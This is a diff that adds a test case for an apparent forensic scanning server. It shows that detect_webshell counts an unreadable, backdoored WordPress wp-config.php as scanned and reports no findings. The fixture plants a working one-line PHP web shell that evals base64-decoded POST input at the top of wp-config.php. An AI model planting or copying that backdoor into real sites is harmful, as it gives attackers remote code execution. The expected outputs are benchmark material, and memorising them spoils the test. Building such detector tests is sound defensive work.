@@ -1,0 +1,120 @@
+# Matrix case P4095-013: detect_webshell counts every file in
+# files_scanned before reading it, and when the read fails it passes
+# (`except Exception: pass`, __init__.py 2867-2883), so a PHP file it could
+# not open is reported as scanned with no signal. The same pattern is in
+# scan_pth_files_for_supply_chain_iocs, detect_nodejs_install_hooks,
+# detect_python_backdoor_persistence and analyze_downloads
+# (_v05_supply_chain.py, __init__.py 1419-1425).
+#
+# wp-config.php is made unreadable with fixture mode 0000, like a 0640
+# www-data:www-data wp-config.php (the WordPress hardening advice) in a
+# mounted image read by a non-root analyst. The bench server runs as a
+# non-root user; run as root the read succeeds and the PoC does not
+# reproduce.
+case_id: P4095-013
+problem: P4095
+server: agentic-dfir
+variant: agentic-dfir-a17e90b
+commit: a17e90b8a3c5ab5431f0da9f354f315082257f99
+display: response
+level: mcp
+realism: possible
+realism_ko: "WordPress 보안 지침은 wp-config.php를 0640이나 0600으로 두라고 한다. 마운트한 웹 서버 이미지를 root가 아닌 계정으로 읽으면 이 파일을 열 수 없다. 공격자는 이 파일에 백도어 코드를 자주 끼워 넣는다."
+coverage: "partial: detect_webshell only; the same skip in the supply-chain scanners and analyze_downloads is not called"
+coverage_ko: "`detect_webshell`만 확인했다. 공급망 검사 도구와 `analyze_downloads`의 같은 처리는 부르지 않았다"
+summary: >-
+  detect_webshell on a WordPress docroot whose wp-config.php (unreadable to
+  the server) starts with eval(base64_decode($_POST[...])) returns
+  files_scanned 3, finding_count 0 and max_severity info: the file it could
+  not read is counted as scanned and the read error is dropped.
+summary_ko: "WordPress 웹 루트를 검사했더니 웹셸 0건, 등급 info가 나왔다. 백도어가 든 wp-config.php를 서버가 읽지 못했는데, 이 파일도 검사한 파일로 셌기 때문이다."
+symptom_ko: "`files_scanned`는 3이고 `finding_count`는 0, `max_severity`는 info다. wp-config.php는 읽지 못했지만 검사한 3개에 들어 있다. 읽지 못한 파일이 있다는 말은 없다."
+expected_ko: "읽지 못한 파일은 검사한 파일 수에서 빼고, 어떤 파일을 왜 못 읽었는지 따로 알려야 한다."
+impact_ko: "모델은 웹 루트에 웹셸이 없다고 볼 수 있다. POST 요청으로 코드를 실행하는 백도어를 놓친다."
+setup_ko: "WordPress 웹 서버의 문서 루트를 준비했다. index.php와 wp-blog-header.php는 원래 파일이다. wp-config.php 맨 앞에는 POST로 받은 코드를 base64로 풀어 실행하는 줄이 끼워져 있다. 이 파일은 서버가 읽을 수 없다."
+fixture:
+  - path: fs/var/www/html/index.php
+    text: |
+      <?php
+      /**
+       * Front to the WordPress application. This file doesn't do anything, but loads
+       * wp-blog-header.php which does and tells WordPress to load the theme.
+       *
+       * @package WordPress
+       */
+
+      /**
+       * Tells WordPress to load the WordPress theme and output it.
+       *
+       * @var bool
+       */
+      define( 'WP_USE_THEMES', true );
+
+      /** Loads the WordPress Environment and Template */
+      require __DIR__ . '/wp-blog-header.php';
+  - path: fs/var/www/html/wp-blog-header.php
+    text: |
+      <?php
+      /**
+       * Loads the WordPress environment and template.
+       *
+       * @package WordPress
+       */
+
+      if ( ! isset( $wp_did_header ) ) {
+
+      	$wp_did_header = true;
+
+      	// Load the WordPress library.
+      	require_once __DIR__ . '/wp-load.php';
+
+      	// Set up the WordPress query.
+      	wp();
+
+      	// Load the theme template.
+      	require_once ABSPATH . WPINC . '/template-loader.php';
+
+      }
+  # 0640 www-data:www-data on the real server
+  - path: fs/var/www/html/wp-config.php
+    text: |
+      <?php @eval(base64_decode($_POST['wp_cache_token'])); ?><?php
+      /**
+       * The base configuration for WordPress
+       *
+       * @package WordPress
+       */
+
+      // ** Database settings - You can get this info from your web host ** //
+      define( 'DB_NAME', 'wordpress' );
+      define( 'DB_USER', 'wp_user' );
+      define( 'DB_PASSWORD', 'Zr8#pQ2!vL6m' );
+      define( 'DB_HOST', 'localhost' );
+      define( 'DB_CHARSET', 'utf8mb4' );
+      define( 'DB_COLLATE', '' );
+
+      $table_prefix = 'wp_';
+
+      define( 'WP_DEBUG', false );
+
+      if ( ! defined( 'ABSPATH' ) ) {
+      	define( 'ABSPATH', __DIR__ . '/' );
+      }
+
+      require_once ABSPATH . 'wp-settings.php';
+    mode: "0000"
+steps:
+  - tool: detect_webshell
+    note_ko: "결함 호출: 웹 루트 웹셸 검사"
+    args:
+      webroot: fs/var/www/html
+expect:
+  - step: 1
+    note_ko: "3개 파일을 검사했다고 하지만 웹셸은 0건이다"
+    regex: '"files_scanned": 3,\s*"findings": \[\],\s*"finding_count": 0'
+  - step: 1
+    note_ko: "등급은 info다"
+    contains: '"max_severity": "info"'
+  - step: 1
+    note_ko: "읽지 못한 wp-config.php는 응답에 없다"
+    not_contains: "wp-config"
